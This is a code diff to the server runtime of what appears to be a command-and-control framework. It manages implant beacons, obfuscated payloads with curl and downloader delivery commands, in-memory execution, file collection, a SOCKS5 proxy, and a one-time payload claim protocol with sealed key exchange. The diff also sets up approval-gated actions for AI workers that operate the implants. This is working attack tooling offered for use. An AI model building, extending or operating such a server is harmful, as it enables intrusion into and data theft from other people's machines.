@@ -49,6 +49,8 @@ READ_ONLY_ACTIONS = {
     "result.get",
     "plugin.list",
     "plugin.show",
+    "plugin.help",
+    "ui.snapshot",
     "audit.tail",
     "approval.list",
     "approval.show",
@@ -69,9 +71,36 @@ READ_ONLY_ACTIONS = {
     "payload.show",
 }
 
+KNOWN_ACTIONS = frozenset({
+    "approval.approve", "approval.approve_all", "approval.list", "approval.pending", "approval.reject",
+    "approval.reject_all", "approval.show", "audit.tail", "beacon.clear", "beacon.clear_all", "beacon.list",
+    "beacon.note", "beacon.order.set", "beacon.settings", "beacon.show", "beacon.stash", "beacon.stop_queue",
+    "auto.global.get", "auto.global.set", "data_plane.access_logs", "data_plane.access_logs.clear",
+    "data_plane.apply", "data_plane.get", "data_plane.start", "data_plane.stop", "file.artifact.delete",
+    "file.artifact.list", "file.artifact.show", "file.collect", "file.download", "file.list", "file.memexec",
+    "file.push", "file.read", "file.settings.get", "file.settings.set", "file.ticket.create",
+    "file.ticket.delete", "file.ticket.delete_invalid", "file.ticket.list", "file.ticket.update",
+    "file.upload", "file.upload_chunk", "file.write", "group.batch_dispatch", "group.create", "group.delete",
+    "group.list", "group.update", "listener.create", "listener.delete", "listener.list", "listener.protocols",
+    "listener.remove", "listener.restart", "listener.show", "listener.start", "listener.stop",
+    "maintenance.cleanup", "maintenance.logs.cleanup", "onboard.registrations.list", "onboard.rules.add",
+    "onboard.rules.delete", "onboard.rules.list", "onboard.rules.update",
+    "payload.generate_onetime", "payload.generate_registration", "payload.list", "payload.obfuscate",
+    "payload.revoke", "payload.rotate", "payload.show", "payload.ttl", "plugin.create", "plugin.delete",
+    "plugin.help", "plugin.list", "plugin.reload", "plugin.save", "plugin.show", "protocol.upgrade",
+    "proxy.info", "proxy.start", "proxy.stop", "result.get", "script.run", "server.capabilities",
+    "server.config.get", "server.config.set", "server.report", "server.status", "task.cancel", "task.create",
+    "task.list", "task.show", "tls.self_signed", "ui.snapshot",
+})
+
 
 class RuntimeErrorBase(Exception):
     pass
+
+
+ONETIME_TERMINATE_SOURCE = "raise SystemExit(0)\n"
+ONETIME_TAKEOVER_RETRIES = 5
+ONETIME_WAIT_MULTIPLIER = 2.0
 
 
 class ServerRuntime:
@@ -89,12 +118,41 @@ class ServerRuntime:
         self.active_payloads: dict[str, dict] = {}
         self.payload_sources: dict[str, str] = {}
         self._seen_nonces: dict[str, float] = {}
+        self._onetime_waiters: dict[str, dict] = {}
         self._poll_cache: dict[tuple[str, str], tuple[float, dict]] = {}
         self._poll_cache_lock = threading.RLock()
         self._lock = threading.RLock()
         self._ensure_config()
         self._purge_payload_history()
         self._load_active_payloads()
+
+    def _refresh_payload_delivery_methods(self, record: dict) -> bool:
+        """Rebuild stored delivery commands with the current formatter.
+
+        Active payload records persist across restarts, so this migrates old
+        commands (for example hash-verifier curl wrappers) without requiring
+        operators to regenerate the payload.
+        """
+        from .payload_builder import PayloadBuilder
+        try:
+            if not isinstance(record, dict) or not record.get("download_url"):
+                return False
+            methods = record.get("methods")
+            if not isinstance(methods, dict) or not methods:
+                return False
+            builder = PayloadBuilder(self)
+            source = str(record.get("_source") or "")
+            if not record.get("_normal_launcher") and source:
+                record["_normal_launcher"] = builder._normal_launcher(source)
+            obfuscated = record.get("obfuscated_methods") if isinstance(record.get("obfuscated_methods"), dict) else {}
+            updated = dict(methods)
+            for name in ("direct_echo", "short_downloader", "curl"):
+                if name in methods:
+                    updated[name] = builder._method_command(record, name, bool(obfuscated.get(name, False)))
+            record["methods"] = updated
+            return True
+        except Exception:
+            return False
 
     def _load_active_payloads(self) -> None:
         directory = self.settings.runtime_dir / "active_payloads"
@@ -113,8 +171,14 @@ class ServerRuntime:
                 if token and payload_id and not record.get("revoked"):
                     expires_at = float(record.get("expires_at") or 0)
                     if not expires_at or expires_at > time.time():
+                        changed = self._refresh_payload_delivery_methods(record)
                         self.active_payloads[token] = record
                         self.payload_sources[payload_id] = source
+                        if changed:
+                            try:
+                                self._persist_active_payload(token, record, source)
+                            except Exception:
+                                pass
                     else:
                         path.unlink(missing_ok=True)
             except Exception:
@@ -164,9 +228,29 @@ class ServerRuntime:
     # ------------------------------------------------------------------
     # Beacon / implant transport
     # ------------------------------------------------------------------
+    def _prune_expired_active_payloads(self) -> None:
+        now = time.time()
+        for token, record in list(self.active_payloads.items()):
+            expires_at = float(record.get("expires_at") or 0)
+            if not record.get("revoked") and not (expires_at and expires_at <= now):
+                continue
+            self.active_payloads.pop(token, None)
+            try:
+                (self.settings.runtime_dir / "active_payloads" / f"{token}.json").unlink(missing_ok=True)
+            except OSError:
+                pass
+
     def _payload_for_token(self, token: str) -> dict:
         record = self.active_payloads.get(token)
         if not record:
+            raise RuntimeErrorBase("unknown or expired payload token")
+        expires_at = float(record.get("expires_at") or 0)
+        if record.get("revoked") or (expires_at and expires_at <= time.time()):
+            self.active_payloads.pop(token, None)
+            try:
+                (self.settings.runtime_dir / "active_payloads" / f"{token}.json").unlink(missing_ok=True)
+            except OSError:
+                pass
             raise RuntimeErrorBase("unknown or expired payload token")
         if record.get("_onboarding_instance") and not self.onboarding.is_registered_token(token):
             raise RuntimeErrorBase("instance token is not registered for online access")
@@ -231,6 +315,167 @@ class ServerRuntime:
                 self.tasks.arm_auto_sequence(beacon_id, auto_tasks)
         return current
 
+    @staticmethod
+    def _onetime_alive_threshold(payload: dict) -> float:
+        try:
+            slow = float((payload.get("settings") or {}).get("slow_interval") or 30.0)
+        except (TypeError, ValueError):
+            slow = 30.0
+        return max(30.0, slow * 2.0)
+
+    def _onetime_beacon_snapshot(self, payload: dict) -> dict:
+        threshold = self._onetime_alive_threshold(payload)
+        beacon_id = str(payload.get("beacon_id") or "")
+        beacon = self.store.read_json(f"beacons/{beacon_id}/beacon.json", default=None)
+        beacon_exists = isinstance(beacon, dict) and not beacon.get("removed")
+        beacon_alive = False
+        if beacon_exists:
+            try:
+                seen = datetime.fromisoformat(str(beacon.get("last_seen", "")))
+                age = (datetime.now(seen.tzinfo) - seen).total_seconds()
+                beacon_alive = age <= threshold
+            except Exception:
+                beacon_alive = False
+        try:
+            claimed_at = float(payload.get("_onetime_claim_at") or 0)
+        except (TypeError, ValueError):
+            claimed_at = 0.0
+        claim_recent = bool(claimed_at and (time.time() - claimed_at) <= threshold)
+        return {
+            "threshold": threshold,
+            "beacon_exists": beacon_exists,
+            "beacon_alive": beacon_alive,
+            "claim_recent": claim_recent,
+            "alive": beacon_alive or claim_recent,
+        }
+
+    def _onetime_identity_alive(self, payload: dict) -> bool:
+        return bool(self._onetime_beacon_snapshot(payload).get("alive"))
+
+    def _prune_onetime_waiter(self, beacon_id: str, now: float | None = None) -> dict | None:
+        waiter = self._onetime_waiters.get(str(beacon_id or ""))
+        if not isinstance(waiter, dict):
+            return None
+        current = time.time() if now is None else float(now)
+        if current > float(waiter.get("expires_at") or 0):
+            self._onetime_waiters.pop(str(beacon_id or ""), None)
+            return None
+        return waiter
+
+    def _handle_onetime_claim(self, request: dict) -> dict:
+        token = str(request.get("payload_token") or "")
+        beacon_id = str(request.get("beacon_id") or "")
+        client_pub = str(request.get("client_pub") or "")
+        payload = self._payload_for_token(token)
+        if str(payload.get("payload_type") or "") != "onetime":
+            raise RuntimeErrorBase("payload is not a one-time payload")
+        if str(payload.get("token") or "") != token or str(payload.get("beacon_id") or "") != beacon_id:
+            raise RuntimeErrorBase("one-time payload identity mismatch")
+        stage2_source = str(payload.get("_stage2_source") or "")
+        if not stage2_source:
+            raise RuntimeErrorBase("one-time stage2 source is missing")
+        try:
+            prime = int(payload["dh_prime"])
+            server_private = int(payload["dh_private"])
+            client_value = int(client_pub)
+        except (KeyError, TypeError, ValueError) as exc:
+            raise RuntimeErrorBase("invalid one-time DH material") from exc
+        if client_value <= 1 or client_value >= prime - 1:
+            raise RuntimeErrorBase("invalid DH client public value")
+        shared = pow(client_value, server_private, prime)
+        key = hashlib.sha256(
+            str(shared).encode("ascii") + b"onetime-kx-v1" + beacon_id.encode("utf-8")
+        ).digest()
+        try:
+            sealed = base64.b64decode(str(request.get("data") or ""), validate=True)
+            inner = json.loads(open_seal(key, sealed, b"onetime-in").decode("utf-8"))
+        except Exception as exc:
+            raise RuntimeErrorBase("invalid one-time claim payload") from exc
+        sent_at = float(inner.get("sent_at", 0) or 0)
+        nonce = str(inner.get("nonce", ""))
+        if abs(time.time() - sent_at) > 300 or len(nonce) < 16:
+            raise RuntimeErrorBase("one-time claim timestamp invalid")
+        host_id = str(inner.get("host_id") or "")[:256]
+        boot_id = str(inner.get("boot_id") or "")[:256]
+        waiter_id = str(inner.get("waiter_id") or "")[:128]
+        try:
+            waiter_attempt = int(inner.get("attempt") or 0)
+        except (TypeError, ValueError):
+            waiter_attempt = 0
+        with self._lock:
+            current = self.active_payloads.get(token)
+            if not current or current.get("revoked") or (float(current.get("expires_at") or 0) and float(current["expires_at"]) <= time.time()):
+                raise RuntimeErrorBase("one-time payload expired or revoked")
+            now = time.time()
+            snapshot = self._onetime_beacon_snapshot(current)
+            stored_host = str(current.get("_last_host_id") or "")
+            stored_boot = str(current.get("_last_boot_id") or "")
+            same_host = bool(host_id and stored_host and host_id == stored_host)
+            boot_changed = bool(same_host and boot_id and stored_boot and boot_id != stored_boot)
+
+            def allow_stage2() -> dict:
+                self._onetime_waiters.pop(beacon_id, None)
+                current.pop("client_pub", None)
+                current.pop("previous_client_pub", None)
+                current["_onetime_claim_at"] = now
+                current["_last_host_id"] = host_id
+                current["_last_boot_id"] = boot_id
+                self.active_payloads[token] = current
+                self._persist_active_payload(token, current, str(current.get("_normal_launcher") or ""))
+                return {"source": stage2_source}
+
+            if boot_changed or not snapshot.get("alive"):
+                response = allow_stage2()
+            elif not same_host or not host_id or not boot_id:
+                # Different host, missing host/boot identity, or an identity
+                # we cannot compare: do not create a takeover waiter.
+                response = {"source": ONETIME_TERMINATE_SOURCE}
+            else:
+                waiter = self._prune_onetime_waiter(beacon_id, now=now)
+                if waiter_id:
+                    if (
+                        not waiter
+                        or str(waiter.get("id") or "") != waiter_id
+                        or str(waiter.get("host_id") or "") != host_id
+                        or str(waiter.get("boot_id") or "") != boot_id
+                        or waiter_attempt < 1
+                    ):
+                        response = {"source": ONETIME_TERMINATE_SOURCE}
+                    else:
+                        max_retries = int(waiter.get("max_retries") or ONETIME_TAKEOVER_RETRIES)
+                        if waiter_attempt >= max_retries or now > float(waiter.get("expires_at") or 0):
+                            self._onetime_waiters.pop(beacon_id, None)
+                            response = {"source": ONETIME_TERMINATE_SOURCE}
+                        else:
+                            waiter["attempts"] = waiter_attempt
+                            waiter["last_attempt_at"] = now
+                            response = {"source": ""}
+                elif waiter:
+                    # A unique waiter already exists (for example B is the
+                    # single candidate while A is alive); C must exit now.
+                    response = {"source": ONETIME_TERMINATE_SOURCE}
+                else:
+                    threshold = float(snapshot.get("threshold") or 30.0)
+                    window = threshold * ONETIME_WAIT_MULTIPLIER
+                    max_retries = ONETIME_TAKEOVER_RETRIES
+                    interval = window / float(max_retries)
+                    waiter = {
+                        "id": "w_" + secrets.token_hex(8),
+                        "host_id": host_id,
+                        "boot_id": boot_id,
+                        "created_at": now,
+                        "expires_at": now + window,
+                        "attempts": 0,
+                        "max_retries": max_retries,
+                        "interval": interval,
+                    }
+                    self._onetime_waiters[beacon_id] = waiter
+                    response = {
+                        "source": f"_wait_for_takeover({waiter['id']!r}, {max_retries}, {interval!r})\n"
+                    }
+        sealed_response = seal(key, json.dumps(response, ensure_ascii=False).encode("utf-8"), b"onetime-out")
+        return {"data": base64.b64encode(sealed_response).decode("ascii")}
+
     def _payload_key(self, payload: dict, client_public: str = "") -> bytes:
         if payload.get("dh_prime") and payload.get("dh_private"):
             prime = int(payload["dh_prime"])
@@ -290,6 +535,8 @@ class ServerRuntime:
             return self.onboarding.verify(request, client_ip=client_ip)
         if kind == "onboard_online":
             return self.onboarding.online(request, client_ip=client_ip)
+        if kind == "onetime_claim":
+            return self._handle_onetime_claim(request)
         token = request.get("payload_token", "")
         payload = self._payload_for_token(token)
         key = self._payload_key(payload, str(request.get("client_pub", "")))
@@ -350,8 +597,21 @@ class ServerRuntime:
                     if isinstance(data, dict) and isinstance(data.get("upgrade"), dict):
                         upgrade_requests.append(data["upgrade"])
                 ack_results.append(result_id)
-            except TaskError:
-                continue
+            except Exception as exc:
+                # A malformed result must not abort the whole poll/claim cycle.
+                # Try to turn it into a task-level failure and always ACK it so
+                # the beacon does not retry the same poison payload forever.
+                try:
+                    self.tasks.record_result(
+                        task_id,
+                        output="",
+                        error=f"invalid result payload: {exc}",
+                        data=None,
+                        beacon_id=str(payload.get("beacon_id", "")),
+                    )
+                except Exception:
+                    pass
+                ack_results.append(result_id)
         concurrency = max(1, min(int(beacon.get("max_concurrent_tasks", 8)), 64))
         active_tasks = max(0, int(beacon.get("active_tasks", 0) or 0))
         limit = min(4, max(0, concurrency - active_tasks))
@@ -550,6 +810,16 @@ class ServerRuntime:
         # Humans always bypass approval policy. AI worker and AI approver
         # actions remain governed by all-allow vs per-action approval.
         if actor in {"ai", "ai_approval"} and self.approval_mode == "per_action" and action not in READ_ONLY_ACTIONS and not action.startswith("approval."):
+            if action not in KNOWN_ACTIONS:
+                return {"status": "error", "error": "unknown action"}
+            try:
+                arg_size = len(json.dumps(args or {}, ensure_ascii=False).encode("utf-8"))
+            except Exception:
+                return {"status": "error", "error": "args must be JSON-serializable"}
+            if arg_size > 128 * 1024:
+                return {"status": "error", "error": "approval args exceed 128KB limit"}
+            if len(self._list_approvals(status="pending")) >= 200:
+                return {"status": "error", "error": "too many pending approvals"}
             if not note:
                 return {"status": "error", "error": "AI write operations require a non-empty note for approval review"}
             approval = self._create_approval(action, args, actor, note=note)
@@ -562,7 +832,59 @@ class ServerRuntime:
             self.store.event("action.failed", {"action": action, "args": args, "error": str(exc), "actor": actor, "origin": origin}, actor=actor)
             return {"status": "error", "error": str(exc) or "operation failed"}
 
+    def ui_snapshot(self, actor: str = "human") -> dict:
+        """Return one compact dashboard payload instead of many list actions."""
+        beacons = []
+        beacon_fields = (
+            "id", "hostname", "username", "remote_ip", "client_ip", "platform", "protocol",
+            "heartbeat_interval", "status", "first_seen", "last_seen", "note", "stashed", "removed",
+        )
+        for item in self.list_beacons():
+            beacons.append({key: item[key] for key in beacon_fields if key in item})
+        listeners = self.listeners.list()
+        task_summary = self.tasks.summary()
+        pending_approvals = 0
+        total_approvals = 0
+        for path in self.store.list_files("approvals", "*.json"):
+            record = self.store.read_json(f"approvals/{path.name}", default={}) or {}
+            if not record:
+                continue
+            total_approvals += 1
+            if record.get("status") == "pending":
+                pending_approvals += 1
+        plugins = self.plugins.list(compact=True)
+        from .access_log import AccessLog
+        transfer_events = AccessLog(self.settings.runtime_dir / "data_plane" / "access_log.jsonl").recent_transfers(limit=20)
+        if actor != "human":
+            for event in transfer_events:
+                event.pop("path", None)
+                event["redacted"] = True
+        server = {
+            "workdir": str(self.settings.workdir),
+            "approval_mode": self.approval_mode,
+            "beacons": len(beacons),
+            "listeners": len(listeners),
+            "tasks": int(task_summary.get("total", 0)),
+            "protocols": self.listeners.protocols(),
+            "plugins": len(plugins),
+            "data_plane": self.data_plane.get(),
+        }
+        return {
+            "server": server,
+            "beacons": beacons,
+            "listeners": listeners,
+            "tasks": task_summary,
+            "approvals": {"pending": pending_approvals, "total": total_approvals},
+            "plugins": plugins,
+            "groups": self._list_groups(),
+            "global_auto": {"tasks": self._global_auto_tasks()},
+            "transfer_events": transfer_events,
+            "server_time": now_iso(),
+        }
+
     async def _dispatch(self, action: str, args: dict, actor: str = "human") -> Any:
+        if action == "ui.snapshot":
+            return self.ui_snapshot(actor=actor)
         if action == "server.status":
             return {
                 "workdir": str(self.settings.workdir),
@@ -632,20 +954,8 @@ class ServerRuntime:
                     pass
             return {"logs_truncated": truncated}
         if action == "server.capabilities":
-            actions = sorted([
-                "approval.approve", "approval.approve_all", "approval.list", "approval.pending", "approval.reject",
-                "approval.reject_all", "approval.show", "audit.tail", "beacon.list", "beacon.show", "file.download",
-                "file.list", "file.read", "file.upload", "file.write", "listener.create", "listener.list",
-                "listener.delete", "listener.protocols", "listener.remove", "listener.restart", "listener.show", "listener.start", "listener.stop",
-                "auto.global.get", "auto.global.set", "beacon.clear", "beacon.clear_all", "beacon.note", "beacon.order.set", "beacon.settings", "beacon.stash", "beacon.stop_queue",
-                "group.batch_dispatch", "group.create", "group.delete", "group.list", "group.update",
-                "payload.generate", "payload.generate_registration", "payload.generate_onetime", "payload.list", "payload.show", "payload.revoke", "payload.rotate", "payload.ttl", "plugin.create", "plugin.delete", "plugin.list", "plugin.reload",
-                "plugin.save", "plugin.show", "protocol.upgrade", "proxy.info", "proxy.start", "proxy.stop",
-                "file.artifact.delete", "file.artifact.list", "file.artifact.show", "file.collect", "file.push", "file.settings.get", "file.settings.set", "file.ticket.create", "file.ticket.delete", "file.ticket.delete_invalid", "file.ticket.list", "file.ticket.update", "file.upload_chunk", "file.memexec", "data_plane.get", "data_plane.access_logs", "data_plane.access_logs.clear", "data_plane.apply", "data_plane.start", "data_plane.stop", "onboard.rules.add", "onboard.rules.delete", "onboard.rules.list", "onboard.rules.update", "onboard.registrations.list", "payload.obfuscate", "result.get", "script.run", "server.capabilities", "maintenance.cleanup", "maintenance.logs.cleanup", "server.config.get", "server.config.set",
-                "server.report", "server.status", "task.cancel", "task.create", "task.list", "task.show", "tls.self_signed",
-            ])
             return {
-                "actions": actions,
+                "actions": sorted(KNOWN_ACTIONS),
                 "read_only_actions": sorted(READ_ONLY_ACTIONS),
                 "approval_mode": self.approval_mode,
                 "approval_exempt_prefix": "approval.",
@@ -686,12 +996,14 @@ class ServerRuntime:
                 host=str(args.get("host", "0.0.0.0")),
                 port=int(args.get("port", 61325)),
                 public_host=str(args.get("public_host", "")),
+                tls_enabled=(bool(args.get("tls_enabled", False)) if "tls_enabled" in args else None),
             )
         if action == "data_plane.start":
             return await self.data_plane.start(
                 host=str(args.get("host", "0.0.0.0")),
                 port=int(args.get("port", 61325)),
                 public_host=str(args.get("public_host", "")),
+                tls_enabled=(bool(args.get("tls_enabled", False)) if "tls_enabled" in args else None),
             )
         if action == "data_plane.stop":
             return await self.data_plane.stop()
@@ -770,10 +1082,11 @@ class ServerRuntime:
             return self.file_manager.memexec(args)
         if action in {"payload.list", "payload.show"}:
             from .payload_builder import PayloadBuilder
+            self._prune_expired_active_payloads()
             def public_payload(record: dict) -> dict:
                 row = PayloadBuilder.public(record)
                 if actor != "human":
-                    for key in ("token", "download_url", "obfuscated_download_url", "methods", "dh_server_pub", "dh_prime"):
+                    for key in ("token", "download_url", "obfuscated_download_url", "methods", "dh_server_pub", "dh_prime", "tls_ca_pem"):
                         row.pop(key, None)
                 return row
             if action == "payload.list":
@@ -784,23 +1097,43 @@ class ServerRuntime:
                     return public_payload(record)
             raise RuntimeErrorBase("payload not found")
         if action == "payload.revoke":
+            from .payload_builder import PayloadBuilder
             payload_id = str(args.get("payload_id", ""))
+            self._prune_expired_active_payloads()
+            removed_tokens = []
+            active_found = False
             for token, record in list(self.active_payloads.items()):
-                if record.get("id") == payload_id:
-                    record["revoked"] = True
-                    record["revoked_at"] = now_iso()
-                    self.active_payloads.pop(token, None)
-                    try:
-                        (self.settings.runtime_dir / "active_payloads" / f"{token}.json").unlink(missing_ok=True)
-                        (self.settings.runtime_dir / "onboarding_downloads" / f"{token}.json").unlink(missing_ok=True)
-                    except OSError:
-                        pass
-                    self.store.event("payload.revoked", {"payload_id": payload_id, "beacon_id": record.get("beacon_id")})
-                    return {"payload_id": payload_id, "revoked": True}
-            raise RuntimeErrorBase("payload not found")
+                if record.get("id") != payload_id and str(record.get("deployment_id") or "") != payload_id:
+                    continue
+                active_found = True
+                record["revoked"] = True
+                record["revoked_at"] = now_iso()
+                self._onetime_waiters.pop(str(record.get("beacon_id") or ""), None)
+                self.active_payloads.pop(token, None)
+                removed_tokens.append(token)
+                try:
+                    (self.settings.runtime_dir / "active_payloads" / f"{token}.json").unlink(missing_ok=True)
+                    (self.settings.runtime_dir / "onboarding_downloads" / f"{token}.json").unlink(missing_ok=True)
+                except OSError:
+                    pass
+                self.store.event("payload.revoked", {"payload_id": payload_id, "beacon_id": record.get("beacon_id")})
+            deployment_result = self.onboarding.revoke_deployment(payload_id)
+            if deployment_result:
+                removed_tokens.extend(deployment_result.get("removed_tokens") or [])
+            if not active_found and not deployment_result:
+                raise RuntimeErrorBase("payload not found")
+            return {
+                "payload_id": payload_id,
+                "revoked": True,
+                "removed_tokens": sorted(set(str(item) for item in removed_tokens if item)),
+                "deployment_revoked": bool(deployment_result),
+            }
         if action == "payload.rotate":
             from .payload_builder import PayloadBuilder
             payload_id = str(args.get("payload_id", ""))
+            self._prune_expired_active_payloads()
+            if self.onboarding.has_deployment(payload_id):
+                return self.onboarding.rotate_payload(payload_id)
             found = None
             for token, record in list(self.active_payloads.items()):
                 if record.get("id") == payload_id:
@@ -809,48 +1142,58 @@ class ServerRuntime:
             if not found:
                 raise RuntimeErrorBase("payload not found")
             old_token, record = found
-            new_token = secrets.token_urlsafe(24)
-            raw_key = secrets.token_bytes(32)
-            record = dict(record)
-            record["token"] = new_token
-            record["key_b64"] = base64.b64encode(raw_key).decode("ascii")
-            record["download_url"] = f"{self.data_plane.base_url}/p/{new_token}"
-            record["obfuscated_download_url"] = str(record.get("obfuscated_download_url") or "").replace(old_token, new_token)
-            for method_name, command in list((record.get("methods") or {}).items()):
-                record["methods"][method_name] = str(command).replace(old_token, new_token)
-            for name in ("dh_prime", "dh_private", "dh_server_pub", "client_pub"):
-                record.pop(name, None)
-            self._persist_active_payload(new_token, record, self.payload_sources.get(payload_id, ""))
-            self.active_payloads.pop(old_token, None)
-            self.active_payloads[new_token] = record
-            try:
-                (self.settings.runtime_dir / "active_payloads" / f"{old_token}.json").unlink(missing_ok=True)
-            except OSError:
-                pass
-            self.store.event("payload.rotated", {"payload_id": payload_id, "beacon_id": record.get("beacon_id")})
-            return PayloadBuilder.public(record)
+            if str(record.get("payload_type") or "") == "onetime":
+                return PayloadBuilder(self).rotate_onetime(record)
+            updated_record = PayloadBuilder(self).regenerate(record, new_token=(str(args.get("token")) if args.get("token") else None))
+            if record.get("_onboarding_instance"):
+                def update_registration(stored):
+                    for item in (stored.get("registrations") or {}).values():
+                        if str(item.get("instance_token") or "") == old_token or str(item.get("beacon_id") or "") == str(record.get("beacon_id") or ""):
+                            item["instance_token"] = str(updated_record.get("token") or "")
+                            if item.get("status") == "online":
+                                item["status"] = "online"
+                self.onboarding.store.update(update_registration)
+                self.onboarding._registered_tokens = None
+            return updated_record
         if action == "payload.ttl":
             from .payload_builder import PayloadBuilder
             payload_id = str(args.get("payload_id", ""))
-            ttl = int(args.get("ttl_seconds") or 0)
+            try:
+                ttl = int(args.get("ttl_seconds") or 0)
+            except (TypeError, ValueError) as exc:
+                raise RuntimeErrorBase("ttl_seconds must be an integer") from exc
+            expires_at = 0 if ttl <= 0 else time.time() + max(30, ttl)
+            self._prune_expired_active_payloads()
+            updated_record = None
             for token, record in list(self.active_payloads.items()):
-                if record.get("id") == payload_id:
-                    record["expires_at"] = 0 if ttl <= 0 else time.time() + max(30, ttl)
-                    self._persist_active_payload(token, record, self.payload_sources.get(payload_id, ""))
-                    download_path = self.settings.runtime_dir / "onboarding_downloads" / f"{token}.json"
-                    if download_path.exists():
-                        try:
-                            data = read_encrypted_json(download_path, self.settings.data_dir) or {}
-                            data.setdefault("record", {})["expires_at"] = record["expires_at"]
-                            data["record"]["revoked"] = False
-                            write_encrypted_json(download_path, self.settings.data_dir, data)
-                        except Exception:
-                            pass
-                    return PayloadBuilder.public(record)
+                if record.get("id") != payload_id and str(record.get("deployment_id") or "") != payload_id:
+                    continue
+                record["expires_at"] = expires_at
+                record["revoked"] = False
+                self.active_payloads[token] = record
+                self._persist_active_payload(token, record, self.payload_sources.get(payload_id, ""))
+                download_path = self.settings.runtime_dir / "onboarding_downloads" / f"{token}.json"
+                if download_path.exists():
+                    try:
+                        data = read_encrypted_json(download_path, self.settings.data_dir) or {}
+                        data.setdefault("record", {})["expires_at"] = expires_at
+                        data["record"]["revoked"] = False
+                        write_encrypted_json(download_path, self.settings.data_dir, data)
+                    except Exception:
+                        pass
+                updated_record = record
+            deployment = self.onboarding.update_payload_expiry(payload_id, expires_at)
+            if updated_record is not None:
+                return PayloadBuilder.public(updated_record)
+            if deployment is not None:
+                return {
+                    "id": payload_id,
+                    "deployment_id": payload_id,
+                    "expires_at": expires_at,
+                    "revoked": False,
+                    "ttl_applied": True,
+                }
             raise RuntimeErrorBase("payload not found")
-        if action == "payload.generate":
-            self.data_plane.ensure_ready()
-            return self.runtime_payload_generate(args)
         if action == "payload.generate_registration":
             self.data_plane.ensure_ready()
             return self.onboarding.generate_registration_payload(args)
@@ -891,12 +1234,16 @@ class ServerRuntime:
         if action == "task.create":
             return self._task_create(args)
         if action == "task.list":
-            return self.tasks.list_tasks(
+            tasks = self.tasks.list_tasks(
                 beacon_id=args.get("beacon_id"),
                 limit=int(args.get("limit", 200) or 200),
+                compact=bool(args.get("compact", False)),
+                output_limit=int(args.get("output_limit", 1200) or 1200),
             )
+            return [self._redact_task_for_ai(item) for item in tasks] if actor != "human" else tasks
         if action == "task.show":
-            return self.tasks.get_task(str(args.get("task_id", "")))
+            task = self.tasks.get_task(str(args.get("task_id", "")))
+            return self._redact_task_for_ai(task) if actor != "human" else task
         if action == "task.cancel":
             return self.tasks.cancel_task(str(args.get("task_id", "")))
         if action == "result.get":
@@ -924,7 +1271,17 @@ class ServerRuntime:
         if action == "file.upload_chunk":
             return self._upload_chunk(args)
         if action == "plugin.list":
-            return self.plugins.list(kind=args.get("kind"), include_source=bool(args.get("include_source")))
+            return self.plugins.list(
+                kind=args.get("kind"),
+                include_source=bool(args.get("include_source")),
+                compact=bool(args.get("compact", False)),
+            )
+        if action == "plugin.help":
+            return self.plugins.help(
+                query=str(args.get("query", "")),
+                kind=args.get("kind"),
+                platform=str(args.get("platform", "")),
+            )
         if action == "plugin.show":
             kind = str(args.get("kind", "implant"))
             name = str(args.get("name", ""))
@@ -948,23 +1305,33 @@ class ServerRuntime:
         if action == "audit.tail":
             return self.store.recent_events(limit=int(args.get("limit", 200)))
         if action == "proxy.info":
-            return self.proxy.info()
+            return self._proxy_public(actor, self.proxy.info())
         if action == "proxy.start":
-            username = str(args.get("username") or "").strip()
-            password = str(args.get("password") or "")
-            if not username or not password:
-                raise RuntimeErrorBase("proxy username and password are required")
+            raw_username = str(args.get("username") or "").strip()
+            raw_password = str(args.get("password") or "")
+            if not raw_username and not raw_password:
+                # Reuse the stored SOCKS5 credentials. This lets an AI worker
+                # start/restart the proxy without ever seeing the password.
+                username = None
+                password = None
+            elif not raw_username or not raw_password:
+                raise RuntimeErrorBase("proxy username and password must be provided together")
+            else:
+                username = raw_username
+                password = raw_password
+            explicit_port = args.get("port") if "port" in args else None
             await self.proxy.start(
-                port=args.get("port"),
+                port=explicit_port,
                 username=username,
                 password=password,
             )
-            data = self.proxy.info()
+            data = self._proxy_public(actor, self.proxy.info())
             data["status"] = "started"
+            data["requested_port"] = int(explicit_port) if explicit_port not in (None, "") else data["port"]
             return data
         if action == "proxy.stop":
             await self.proxy.stop()
-            data = self.proxy.info()
+            data = self._proxy_public(actor, self.proxy.info())
             data["status"] = "stopped"
             return data
         if action == "protocol.upgrade":
@@ -1012,25 +1379,6 @@ class ServerRuntime:
         if action == "approval.reject_all":
             return self._reject_all_approvals(actor)
         raise RuntimeErrorBase(f"unknown action: {action}")
-
-    def runtime_payload_generate(self, args: dict) -> dict:
-        from .payload_builder import PayloadBuilder
-
-        self.data_plane.ensure_ready()
-        builder = PayloadBuilder(self)
-        return builder.generate(
-            listener_id=str(args.get("listener_id", "")),
-            name=str(args.get("name", "单阶段载荷")),
-            public_url=args.get("public_url"),
-            public_host_override=str(args.get("public_host") or args.get("host") or ""),
-            fast_interval=float(args.get("fast_interval", 5.0)),
-            slow_interval=float(args.get("slow_interval", 600.0)),
-            finish_delay=float(args.get("finish_delay", 5.0)),
-            jitter=float(args.get("jitter", 0.2)),
-            max_concurrent_tasks=int(args.get("max_concurrent_tasks", 8)),
-            initial_interval=float(args.get("initial_interval", args.get("fast_interval", 5.0))),
-            ttl_seconds=int(args.get("ttl_seconds", 0) or 0),
-        )
 
     def runtime_payload_obfuscate(self, args: dict) -> dict:
         from .payload_builder import PayloadBuilder
@@ -1308,6 +1656,25 @@ class ServerRuntime:
                 )
                 created.append(task)
         return {"group_id": group_id, "created": created, "skipped": skipped}
+
+    @staticmethod
+    def _proxy_public(actor: str, data: dict) -> dict:
+        result = dict(data or {})
+        if actor != "human":
+            result["password_set"] = bool(result.get("password"))
+            result["password"] = ""
+        return result
+
+    @classmethod
+    def _redact_task_for_ai(cls, task: dict) -> dict:
+        if not isinstance(task, dict):
+            return task
+        out = dict(task)
+        if "args" in out:
+            out["args"] = cls._redact_secrets(out.get("args") or {})
+        if "result" in out and isinstance(out.get("result"), dict):
+            out["result"] = cls._redact_secrets(out["result"])
+        return out
 
     @classmethod
     def _redact_secrets(cls, value, key: str = ""):
